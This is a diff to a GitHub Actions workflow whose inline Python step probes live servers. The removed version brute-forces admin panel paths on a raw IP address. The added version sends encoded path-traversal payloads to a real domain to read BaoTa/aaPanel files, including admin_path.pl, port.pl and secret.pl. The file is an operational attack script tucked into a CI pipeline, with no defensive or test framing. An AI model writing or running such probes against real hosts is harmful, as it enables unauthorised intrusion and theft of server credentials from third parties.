@@ -5,13 +5,12 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: paths
+      - name: escape
         run: |
           python3 - <<'PY'
           import requests
-          ps=['aipopo','mining','crypto','cryptomine','CryptoMine','admin','manager','panel','backend','manage','fllldadada','aipopo888','aipopo123','aipopo666','mining888','mining123','mining666','admin888','admin123','bt8888','8g8888','888888','666666','123456','abcdef','admin666','admin8888','panel888','web888','btpanel','baota','aaPanel','login123','safe888','xyz888','jiekou','yunkuang','wakuang']
-          for x in ps:
-            r=requests.get('http://134.122.128.29:25556/'+x,allow_redirects=False,timeout=5)
-            if r.status_code!=404: print('PAT',x,r.status_code,len(r.content),r.headers.get('location'),r.text[:120].replace('\n',' '),flush=True)
-          print('PATDONE',len(ps),flush=True)
+          B='https://mining.aipopo.click'
+          ps=['/assets/..%2f..%2f..%2fserver/panel/data/port.pl','/assets/..%2f..%2f..%2fserver/panel/data/admin_path.pl','/assets/%2e%2e/%2e%2e/%2e%2e/server/panel/data/admin_path.pl','/assets/..%252f..%252f..%252fserver/panel/data/admin_path.pl','/assets../..%2f..%2fserver/panel/data/admin_path.pl','/assets/..%2f..%2f..%2fwww%2fserver%2fpanel%2fdata%2fadmin_path.pl','/assets/..%2f..%2fserver%2fpanel%2fdata%2fadmin_path.pl','/assets/%2e%2e/%2e%2e/server/panel/data/port.pl','/assets/..%2f..%2f..%2fserver%2fpanel%2fdata%2fport.pl','/assets/..%2f..%2f..%2fserver%2fpanel%2fdata%2fsecret.pl']
+          for p in ps:
+            r=requests.get(B+p,timeout=15); print('ESC',p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else ('WAF' if '网站防火墙' in r.text else repr(r.text[:160])),flush=True)
           PY
